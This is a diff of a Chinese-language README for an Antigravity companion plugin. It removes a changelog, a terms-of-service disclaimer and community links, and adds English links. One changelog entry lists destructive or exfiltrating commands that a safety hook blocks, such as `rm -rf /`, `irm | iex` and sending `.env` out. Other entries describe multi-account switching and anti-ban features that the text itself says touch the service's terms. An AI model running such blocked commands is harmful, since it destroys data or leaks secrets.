-- **工程纪律 & 原生少回合（`codeDiscipline` / `nativeFastIo`）**：两项纯 `AGENTS.md` 精简规则开关（零 MCP、零额外审查延迟），专治 AI 瞎猜改代码、堆废话兜底与来回碎步查询。
-- **本地防误删护栏（`dangerGuard`）**：纯本地 `PreToolUse` 钩子（0 Token 消耗、关闭时不启进程），毫秒级硬拦截 `rm -rf /` / `format` / `irm | iex` / 外传 `.env` 等毁灭命令，对 `git reset --hard` / 强推 / 递归删业务目录 / `DROP TABLE` 等强弹人工确认；点 `?` 可看实时拦截记录。
-- **左侧会话悬停防误触**：修复壁纸透明模式下长会话名与右侧操作图标重叠的问题——悬停时标题自动截断留白（行高 0 抖动），并隐藏极易误点的悬停「归档」图标（仅保留置顶与 `⋮` 更多菜单）。
-
-### `v1.3.3`（2026-11-29）— 增强页去伪存真瘦身 & Windows 软链入口修复
-- **增强页瘦身**：直接移除「先目录再精读」与「压输出砍废话」——**实测下来基本屁用没有**（Antigravity 原生 `read_file` 分行免审与长日志自动截断已覆盖绝大多数场景，绕走 MCP 切片反而多走一次审查），增强页精简为 3 项实用开关（打包合并做 / 首字优化 / 防审省额度）。
-- **Windows 软链入口修复**：吸纳 PR #12（`@Elosiad`），主侧边栏、`boost_mcp` 与 `scan_worker` 统一改为 `fs.realpathSync` 入口比对，彻底修复 `~/.gemini/config` 为 NTFS Junction / 软链时启动静默退出的问题。
-
-### `v1.3.2`（2026-11-29）— 防封回调「仅禁高危」、PR #11、多屏缩放与 RPC 节流
-- **默认档位回调**：防封默认改为 **仅禁高危**（仅禁用多账号切号），保留用户原有原生壁纸、状态栏与免 TUN 代理配置。
-- **吸纳 PR #11（`@GreenNa717`）**：补齐 CDP 失权熔断、退位保留新实例宿主 DOM（杜绝交接闪现）、补注前重读磁盘最新配置、租约 `fs.watch` 毫秒级退位与探活首连保护。
-- **桌宠多屏混合 DPI 修复**：右键菜单、二级菜单、穿透锁徽章、跨屏拖拽与漫步边界统一改用 Win32 物理像素定位，彻底修复多屏缩放不一致时菜单飞偏与拖拽跳变。
-- **额度 RPC 节流与闲置退避**：`GetUserStatus` 订阅档位独立缓存 30 分钟，官方额度查询活跃 2 分钟 / 无活动闲置自动退避至 10 分钟（防轮询自锁 + 异常指数退避），挂机期间 scoped RPC 与宿主遥测流量降低约 95%。
-
-### `v1.3.1`（2026-11-29）— 更新公告全面瘦身与重点高亮改版
-- **全历史精简**：重写 `v1.0.0` 至 `v1.3.1` 全部更新日志，砍掉冗长实现流水账，一眼抓重点。
-- **弹窗视觉升级**：内置更新公告弹窗新增 **分类标签胶囊** 与 **重点数据加粗高亮**。
-
-### `v1.3.0`（2026-11-29）— 四档防封模式、首字优化与防审省额度
-- **四档防封模式**：支持关闭 / 仅禁高危 / **禁中高危（默认）** / 全禁严格，**自动记忆各档设置**不丢失。
-- **首字优化（`ttftBoost`）**：读本地大图先压 **≤1280px WebP**，4 张 2.5K 截图实测续聊平均首字 **9.76s → 5.65s（-42.1%）**，弹窗内置对比图。
-- **防审省额度（`auditSaver`）**：顺应白名单减少误审扣额，内置后台三级外审消耗与 429 限流实时看板，支持 MCP 工具开关热刷新。
-- **稳定性修复**：根治重启后 **状态栏重叠闪烁** 与 **过期额度锁死**，合入 PR #10（`@x1051445024`）性能与中文输入法失焦修复。
-
-### `v1.2.4`（2026-11-28）— 修复 `/compact` 误触发掌握汇报
-- 合入 PR #9（`@Elosiad`）：跳过 **`/compact`** 上下文压缩请求，不再污染压缩摘要。
-
-### `v1.2.3`（2026-11-28）— 修复升级后美化失效死锁
-- 新增独立退出原子落盘进程，解决 Windows 升级覆盖后文件锁导致 **壁纸 / HUD / 汉化无法补注** 的问题。
-
-### `v1.2.2`（2026-11-27）— 深度中文汉化 v2、「增强」页与免 TUN 代理
-- **深度中文汉化 v2**：词典驱动覆盖宿主界面，切回英文可无损还原。
-- **新增「增强」页**：提供默认关闭的 **批处理 / 先看目录 / 压日志** 三项加速开关。
-- **免 TUN 代理 & 安全加固**：支持系统与 HTTP/SOCKS5 代理测速、macOS/Linux 系统钥匙串与卸载自动还原自休眠。
-
-### `v1.2.1`（2026-11-27）— macOS 原生桌宠、界面精简与账号加权总余量
-- **macOS 原生桌宠**：合入 PR #8（`@WhiteNorth`）原生 Swift 透明桌宠并补齐防误杀与节能降频。
-- **界面瘦身 & 加权总余量**：精简冗余文案，自动识别 Free / Pro / **Ultra 5x / Ultra 20x** 并加权汇总总余量。
-
-### `v1.2.0`（2026-11-27）— 全链路内存/显存减负 & 轻量省显存模式
-- **内存/显存大瘦身**（Issue #7）：流式扫描消除 **300–520 MB** 峰值、伴侣禁止放大解码与空闲自动暂停。
-- **轻量省显存模式**：新增可选开关，一键关闭毛玻璃与装饰动画进一步省资源。
-
-### `v1.1.9`（2026-11-27）— 新增「Gemini 猫娘」按需下载桌宠
-- 主包仅留 **69 KB** 预览占位卡，点击按需拉取 **144 帧高清动画包**（带代理与 SHA-256 校验），可随时删包。
-
-### `v1.1.8`（2026-11-26）— 官方合规额度通道 & 额度总开关
-- 优先走 CLI `statusLine` 零请求快照、**彻底禁绝直连探测接口**；新增「其他」页 **额度查询总开关** 及关闭后全界面无缝补位。
-
-### `v1.1.7`（2026-11-26）— 多账号分组管理 & 消除 AT 过期误报
-- 支持自定义与预置账号分组联动统计；消除闲置号 **AT 过期误报**，根治异常提示条闪烁并严禁轮询封禁/过期号。
-
-### `v1.1.6`（2026-11-26）— 异常账号管理、修复侧栏消失 & 吸顶栏遮罩
-- 合入 PR #5（`@GreenNa717`）新增异常识别与 **低风控一键刷新 AT**；合入 PR #6（`@Elosiad`）修复 **侧栏 Projects 列表消失**；全站吸顶栏升级 1:1 同源壁纸遮罩。
-
-### `v1.1.5`（2026-11-25）— 修复持久注入报 ENOENT
-- Electron 运行时自动改用 `original-fs` 读写磁盘文件，修复升级后无法写回补丁的问题。
-
-### `v1.1.4`（2026-11-25）— 持久纯 CSS 整机壁纸、毛玻璃全覆盖 & 额度双圆环
-- **方案三持久壁纸**：免快捷方式且文字 **100% 锐利**，主窗与控制台无缝共享整机壁纸与毛玻璃质感。
-- **原生底栏 & 保守切号**：升级 Shadow DOM 状态栏新增 **5h/周双圆环额度** 与丝滑帘幕动画；切号全面对齐 Cockpit 低风控策略。
-
-### `v1.1.3`（2026-11-24）— AGY 全量内存管理 & 桌宠多行进度气泡
-- 顶栏新增 **实时 RAM 胶囊** 与一键安全瘦身；根治底部 HUD 乱串并提供 **零 UIA 省内存模式**；桌宠气泡支持独立 5h/周变量与多行「会话进展」。
-
-### `v1.1.2`（2026-11-24）— 可插拔 AI 桌宠工作室（PR #3）
-- 合入 PR #3（`@GreenNa717`）：新增 **6 轨帧动画工作室**、透明桌宠伴侣、实时额度气泡与 **AI 生图制帧 MCP 工具链**。
-
-### `v1.1.1`（2026-11-24）— 更新公告一键升降级 & OAuth 自动续签
-- 顶栏新增全版本更新公告弹窗，支持任意版本 **一键更新 / 回退**；修复 OAuth 401 误报并打通全链路自动续签。
-
-### `v1.1.0`（2026-11-24）— 多账号安全管理与自动切号上线
-- 新增 **DPAPI 硬件加密多账号中心**、浏览器 OAuth 一键授权、一键备份切号与 **额度耗尽自动切号**；掌握页新增消息输入框。
-
-### `v1.0.11` ~ `v1.0.13`（2026-11-22）— 官方配额圆环、精准首字（TTFT）与防闪黑加固
-- 上线免配置 **5h/周配额圆环看板** 与顶栏等高锁定；打通纳秒级 **真实首字（TTFT）** 与精确速率；根治壁纸闪黑、崩溃并支持休眠/锁屏自动恢复。
-
-### `v1.0.8` ~ `v1.0.10`（2026-11-21）— Win + WSL2 适配、请求明细与自适应排版
-- 完整支持 **Win + WSL2（含 NAT）** 整机壁纸与侧栏防叠色；新增 **10 项单次请求明细弹窗**、宽窄屏自适应排版与全屏隐藏 HUD 联动。
-
-### `v1.0.6` ~ `v1.0.7`（2026-11-21）— 底部状态栏自由勾选 & GPU 硬件加速贴背
-- 点击底部圆环自由勾选显示项并附悬停打开指引；贴背伴侣升级 **GPU 硬件加速 + VSync 跟窗**，修复 10 项统计精度问题。
-
-### `v1.0.1` ~ `v1.0.5`（2026-11-20 ~ 21）— 权威子 Agent 状态、全窗图片灯箱与一键自更新
-- 接入权威子 Agent 状态与安全路径校验；掌握页支持 **内联图片预览** 与 **100% 不透明原生全窗灯箱**；顶栏新增一键自更新与会话跳转。
-
-### `v1.0.0`（2026-11-20）— 首个开源正式版
-- 首发交付 **通用（遥测与配额）**、**掌握（多 Agent 协作与历程）**、**美化（主题/壁纸/底部 HUD）** 三大模块及全平台一键安装脚本。
-
-</details>
-
----
-
-## 合规边界与免责声明
-
-- **默认零侵入运行**：首次安装默认处于防封模式 **「禁中高危」**，仅安装于 `~/.gemini/config/plugins/agy-monitor`，**不修改** Antigravity 安装目录、`app.asar` 或宿主 `~/.gemini/config/config.json`，不读取/刷新外部 OAuth 凭证，不拦截代理流量。如需完全禁止本机回环额度 RPC，可切换至「极致防封」并改用官方 CLI `statusLine` 被动同步。
-- **可选高危/中危功能与官方条款提示**：根据 [Google Antigravity 服务条款](https://antigravity.google/terms/) 第 6 条：
-  - **多账号 OAuth / 切号** 涉及条款 `6(a)`（官方运行时外使用 OAuth 凭证）与 `6(c)`（权益池化/多号轮换风险）；
-  - **原生持久注入（`app.asar`）/ CDP 注入 / 宿主汉化 / 免 TUN 代理注入** 涉及条款 `6(b)`（修改或介入官方 Antigravity 运行时，官方允许清单仅适用于未修改的官方客户端）。
-  - 以上能力默认锁定灰显，仅在用户在「其他」页主动降级或关闭防封模式并在弹窗中明确确认后才解锁。
-- **免责声明**：本项目为开源技术研究与辅助工具，所有配置与凭据仅保存于用户本机，绝不上传或外传。主动调低或关闭防封模式属用户自主知情行为，可能触发 Google Antigravity 服务访问受限或暂停（依据官方条款通常仅影响 Antigravity 访问权限且提供申诉通道，不影响 Google 主账号）。因使用、修改本插件或降级/关闭防封模式所导致的任何账号受限、配额异常、客户端损坏或数据损失，均由使用者自行承担，插件作者及贡献者不承担任何直接或间接责任。
-
-## 社区支持与反馈
-
-- **LINUX DO 社区专属讨论帖**：[https://linux.do/t/topic/3208181](https://linux.do/t/topic/3208181)
-- **问题反馈 / 功能建议**：[GitHub Issues](https://github.com/aishadiaodeqishui/agy-monitor/issues)
-- 如果 **AGY Console** 帮你省下了额度或让桌面变得更顺眼，欢迎点一个免费的 **Star ⭐** 支持持续更新！
+- **LINUX DO Discussion Thread**: [https://linux.do/t/topic/3208181](https://linux.do/t/topic/3208181)
+- **Issues & Bug Reports**: [GitHub Issues](https://github.com/aishadiaodeqishui/agy-monitor/issues)
+- If **AGY Console** improves your workflow or saves your quota, consider leaving a **Star ⭐**!
